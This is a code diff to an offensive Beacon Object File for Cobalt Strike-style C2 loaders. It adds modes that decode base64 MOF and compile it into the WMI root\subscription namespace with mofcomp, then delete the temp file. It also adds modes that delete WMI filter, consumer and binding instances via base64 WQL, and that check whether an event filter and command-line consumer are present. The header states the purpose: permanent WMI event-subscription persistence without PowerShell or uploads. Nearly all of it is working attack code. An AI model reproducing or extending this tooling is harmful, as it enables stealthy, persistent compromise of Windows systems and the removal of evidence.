@@ -17,6 +17,16 @@
  *                  (MOFCHUNK) so CoffeeLdr / BeaconPrintf buffers never truncate large strings.
  *   LIST  (cmd=3): pure C COM WQL query listing stored Id keys and sizes.
  *   CLEAN (cmd=4): pure C COM — deletes a single instance by Id, or all instances + the CIM class.
+ *   MOFCOMPILE_B64 (cmd=5): decodes base64-encoded raw .mof text from data_b64, writes a temp .mof,
+ *                           compiles it into `ns` (e.g. root\subscription) with mofcomp.exe, then
+ *                           DELETES the temp .mof. Lets operators create permanent WMI event
+ *                           subscriptions over InlineExecute with no PowerShell and no upload.
+ *   DELETE_WQL_B64 (cmd=6): decodes base64 WQL SELECT query from data_b64 in namespace `ns` and calls
+ *                           IWbemServices::DeleteInstance on each matching instance (__PATH).
+ *                           Used to cleanly remove event filters, consumers and bindings without
+ *                           touching the built-in class definitions and without PowerShell.
+ *   SUB_STATUS (cmd=7): pure C COM presence check of __EventFilter and CommandLineEventConsumer
+ *                       named `key` in root\subscription (emits SUBSTATUS<TAB>key<TAB>0/1<TAB>0/1).
  *
  * CoffeeLdr compatible (Cobalt Strike inline-execute / Maelstrom InlineExecute):
  * uses BeaconData* + BeaconPrintf + DLL$Func imports only. No CRT imports.
@@ -75,6 +85,9 @@ DLLIMP void    WINAPI OLEAUT32$VariantClear(VARIANT *);
 #define CMD_READ  2
 #define CMD_LIST  3
 #define CMD_CLEAN 4
+#define CMD_MOFCOMPILE_B64 5
+#define CMD_DELETE_WQL_B64 6
+#define CMD_SUB_STATUS     7
 
 #define F_CLEAN_ALL 1
 
@@ -207,9 +220,9 @@ static void wmi_close(WmiConn *c) {
 
 /* Execute a WQL string and return forward-only enumerator (NULL on failure). */
 static void *wmi_exec_query(void *svc, const char *wql) {
-    WCHAR wlang[32], wq[1024];
+    WCHAR wlang[32], wq[1536];
     a_to_w("WQL", wlang, 32);
-    a_to_w(wql, wq, 1024);
+    a_to_w(wql, wq, 1536);
     BSTR bl = OLEAUT32$SysAllocString(wlang);
     BSTR bq = OLEAUT32$SysAllocString(wq);
     void *en = NULL;
@@ -545,6 +558,179 @@ static void do_clean(const char *ns, const char *cls, const char *key, int clean
     wmi_close(&c);
 }
 
+/* ------------------------------------------------------------------------- */
+/* Base64 decoder (CRT-free) + MOF compile / WQL delete modes for persistence   */
+/* ------------------------------------------------------------------------- */
+
+static int b64_val(char c) {
+    if (c >= 'A' && c <= 'Z') return c - 'A';
+    if (c >= 'a' && c <= 'z') return c - 'a' + 26;
+    if (c >= '0' && c <= '9') return c - '0' + 52;
+    if (c == '+') return 62;
+    if (c == '/') return 63;
+    return -1;
+}
+
+/* Decodes base64 (ignoring CR/LF/space/tab). Returns decoded length or -1 on bad input. */
+static int b64_decode_alloc(const char *in, char **out) {
+    unsigned int ilen = s_len(in);
+    unsigned int cap = (ilen / 4 + 2) * 3 + 4;
+    unsigned char *dst = (unsigned char *)KERNEL32$HeapAlloc(KERNEL32$GetProcessHeap(), 8, cap);
+    if (!dst) return -1;
+    unsigned int o = 0;
+    int acc = 0, bits = 0;
+    for (unsigned int i = 0; i < ilen; i++) {
+        char c = in[i];
+        if (c == '\r' || c == '\n' || c == ' ' || c == '\t') continue;
+        if (c == '=') break;
+        int v = b64_val(c);
+        if (v < 0) { KERNEL32$HeapFree(KERNEL32$GetProcessHeap(), 0, dst); return -1; }
+        acc = (acc << 6) | v;
+        bits += 6;
+        if (bits >= 8) {
+            bits -= 8;
+            dst[o++] = (unsigned char)((acc >> bits) & 0xff);
+        }
+    }
+    dst[o] = 0;
+    *out = (char *)dst;
+    return (int)o;
+}
+
+/* cmd=5: compile arbitrary base64-encoded MOF into target namespace via mofcomp, delete temp .mof. */
+static void do_mofcompile_b64(const char *ns, const char *mof_b64) {
+    char *mof_text = NULL;
+    int mlen = b64_decode_alloc(mof_b64, &mof_text);
+    if (mlen <= 0 || !mof_text) {
+        BeaconPrintf(CALLBACK_OUTPUT, "[-] MOFCOMPILE_B64: failed to decode base64 MOF.\n");
+        return;
+    }
+
+    char tmpdir[MAX_PATH];
+    tmpdir[0] = 0;
+    DWORD tn = KERNEL32$GetTempPathA(MAX_PATH, tmpdir);
+    if (tn == 0 || tn >= MAX_PATH) { m_copy(tmpdir, "C:\\Windows\\Temp\\", 18); tmpdir[18] = 0; }
+
+    char mof_path[MAX_PATH + 32];
+    mof_path[0] = 0;
+    a_append(mof_path, sizeof(mof_path), tmpdir);
+    a_append(mof_path, sizeof(mof_path), "ms_sub_");
+
+    unsigned int tk = KERNEL32$GetTickCount();
+    char rev[16]; int rn = 0;
+    if (!tk) rev[rn++] = '0';
+    while (tk > 0 && rn < 14) { rev[rn++] = (char)('0' + (tk % 10)); tk /= 10; }
+    while (rn > 0) {
+        int l = (int)s_len(mof_path);
+        mof_path[l] = rev[--rn]; mof_path[l + 1] = 0;
+    }
+    a_append(mof_path, sizeof(mof_path), ".mof");
+
+    HANDLE hf = KERNEL32$CreateFileA(mof_path, GENERIC_WRITE, 0, NULL, CREATE_ALWAYS, FILE_ATTRIBUTE_NORMAL, NULL);
+    if (hf == INVALID_HANDLE_VALUE) {
+        BeaconPrintf(CALLBACK_OUTPUT, "[-] MOFCOMPILE_B64: cannot write temp MOF %s (gle=%lu)\n",
+                     mof_path, (unsigned long)KERNEL32$GetLastError());
+        KERNEL32$HeapFree(KERNEL32$GetProcessHeap(), 0, mof_text);
+        return;
+    }
+    DWORD written = 0;
+    KERNEL32$WriteFile(hf, mof_text, (DWORD)mlen, &written, NULL);
+    KERNEL32$CloseHandle(hf);
+    KERNEL32$HeapFree(KERNEL32$GetProcessHeap(), 0, mof_text);
+
+    BeaconPrintf(CALLBACK_OUTPUT, "[*] Compiling inline MOF (%d bytes) into namespace %s...\n", (unsigned int)mlen, ns);
+    run_mofcomp(ns, mof_path);
+    KERNEL32$DeleteFileA(mof_path);
+    BeaconPrintf(CALLBACK_OUTPUT, "[+] Temp subscription MOF deleted (not registered in AUTORECOVER).\n");
+}
+
+/* cmd=6: run a WQL SELECT in namespace ns and DeleteInstance every returned row by __PATH.
+ * Never deletes class definitions — safe for cleaning instances from built-in classes
+ * such as __EventFilter, CommandLineEventConsumer and __FilterToConsumerBinding. */
+static void do_delete_wql_b64(const char *ns, const char *wql_b64) {
+    char *wql = NULL;
+    int wlen = b64_decode_alloc(wql_b64, &wql);
+    if (wlen <= 0 || !wql) {
+        BeaconPrintf(CALLBACK_OUTPUT, "[-] DELETE_WQL_B64: failed to decode base64 WQL.\n");
+        return;
+    }
+    if (wlen > 1400) {
+        BeaconPrintf(CALLBACK_OUTPUT, "[-] DELETE_WQL_B64: WQL too long (%d > 1400 chars).\n", wlen);
+        KERNEL32$HeapFree(KERNEL32$GetProcessHeap(), 0, wql);
+        return;
+    }
+
+    WmiConn c;
+    if (!wmi_connect(ns, &c)) {
+        wmi_close(&c);
+        KERNEL32$HeapFree(KERNEL32$GetProcessHeap(), 0, wql);
+        return;
+    }
+
+    void *en = wmi_exec_query(c.svc, wql);
+    int deleted = 0, failed = 0;
+    if (en) {
+        for (int round = 0; round < 1024; round++) {
+            void *obj = NULL;
+            unsigned long got = 0;
+            HRESULT hr = ((IEnumWbemClassObject *)en)->lpVtbl->Next((IEnumWbemClassObject *)en, 3000, 1, (IWbemClassObject **)&obj, &got);
+            if (hr != 0 || got == 0 || !obj) break;
+            VARIANT v;
+            variant_init_empty(&v);
+            WCHAR prop[16];
+            a_to_w("__PATH", prop, 16);
+            if (IWbemClassObject_Get((IWbemClassObject *)obj, prop, 0, &v, NULL, NULL) == 0 && V_VT(&v) == VT_BSTR && V_BSTR(&v)) {
+                HRESULT dhr = ((IWbemServices *)c.svc)->lpVtbl->DeleteInstance((IWbemServices *)c.svc, V_BSTR(&v), 0, NULL, NULL);
+                if (dhr == 0) deleted++; else failed++;
+            } else {
+                failed++;
+            }
+            OLEAUT32$VariantClear(&v);
+            ((IUnknown *)obj)->lpVtbl->Release((IUnknown *)obj);
+        }
+        ((IUnknown *)en)->lpVtbl->Release((IUnknown *)en);
+    } else {
+        BeaconPrintf(CALLBACK_OUTPUT, "[-] DELETE_WQL_B64: WQL ExecQuery failed (check syntax and namespace %s).\n", ns);
+    }
+    BeaconPrintf(CALLBACK_OUTPUT, "[+] DELETE_WQL_B64 done: deleted %d instance(s), %d failure(s) in %s.\n", deleted, failed, ns);
+    wmi_close(&c);
+    KERNEL32$HeapFree(KERNEL32$GetProcessHeap(), 0, wql);
+}
+
+/* cmd=7: pure C COM check whether an __EventFilter and CommandLineEventConsumer with key `key`
+ * exist in root\subscription. Emits: SUBSTATUS\t<key>\t<filter:0|1>\t<consumer:0|1>. */
+static int wmi_instance_exists_by_name(void *svc, const char *cls, const char *name) {
+    char wql[384];
+    wql[0] = 0;
+    a_append(wql, sizeof(wql), "SELECT Name FROM ");
+    a_append(wql, sizeof(wql), cls);
+    a_append(wql, sizeof(wql), " WHERE Name = \"");
+    a_append(wql, sizeof(wql), name);
+    a_append(wql, sizeof(wql), "\"");
+    void *en = wmi_exec_query(svc, wql);
+    int exists = 0;
+    if (en) {
+        void *obj = NULL;
+        unsigned long got = 0;
+        HRESULT hr = ((IEnumWbemClassObject *)en)->lpVtbl->Next((IEnumWbemClassObject *)en, 2000, 1, (IWbemClassObject **)&obj, &got);
+        if (hr == 0 && got > 0 && obj) {
+            exists = 1;
+            ((IUnknown *)obj)->lpVtbl->Release((IUnknown *)obj);
+        }
+        ((IUnknown *)en)->lpVtbl->Release((IUnknown *)en);
+    }
+    return exists;
+}
+
+static void do_sub_status(const char *key) {
+    WmiConn c;
+    if (!wmi_connect("root\\subscription", &c)) { wmi_close(&c); return; }
+    int f = wmi_instance_exists_by_name(c.svc, "__EventFilter", key);
+    int k = wmi_instance_exists_by_name(c.svc, "CommandLineEventConsumer", key);
+    BeaconPrintf(CALLBACK_OUTPUT, "SUBSTATUS\t%s\t%d\t%d\n", key, f, k);
+    wmi_close(&c);
+}
+
 /* Entry point (CoffeeLdr calls go). All buffers for strings kept modest to avoid chkstk. */
 void go(char *args, int alen) {
     datap p;
@@ -568,7 +754,7 @@ void go(char *args, int alen) {
 
     BeaconPrintf(CALLBACK_OUTPUT, "mofstore BOF: cmd=%d ns=%s cls=%s key=%s\n", cmd, ns, cls, key);
 
-    if (!is_ident(cls)) {
+    if (cmd >= CMD_STORE && cmd <= CMD_CLEAN && !is_ident(cls)) {
         BeaconPrintf(CALLBACK_OUTPUT, "[-] Invalid class name '%s' (must be [A-Za-z_][A-Za-z0-9_]*)\n", cls);
         return;
     }
@@ -587,6 +773,18 @@ void go(char *args, int alen) {
             break;
         case CMD_CLEAN:
             do_clean(ns, cls, key, (flags & F_CLEAN_ALL));
+            break;
+        case CMD_MOFCOMPILE_B64:
+            if (!s_b64 || !s_b64[0]) { BeaconPrintf(CALLBACK_OUTPUT, "[-] MOFCOMPILE_B64: data_b64 empty.\n"); return; }
+            do_mofcompile_b64(ns, s_b64);
+            break;
+        case CMD_DELETE_WQL_B64:
+            if (!s_b64 || !s_b64[0]) { BeaconPrintf(CALLBACK_OUTPUT, "[-] DELETE_WQL_B64: data_b64 empty.\n"); return; }
+            do_delete_wql_b64(ns, s_b64);
+            break;
+        case CMD_SUB_STATUS:
+            if (!is_safe_key(key)) { BeaconPrintf(CALLBACK_OUTPUT, "[-] SUB_STATUS: invalid key/name.\n"); return; }
+            do_sub_status(key);
             break;
         default:
             BeaconPrintf(CALLBACK_OUTPUT, "[-] Unknown cmd %d\n", cmd);
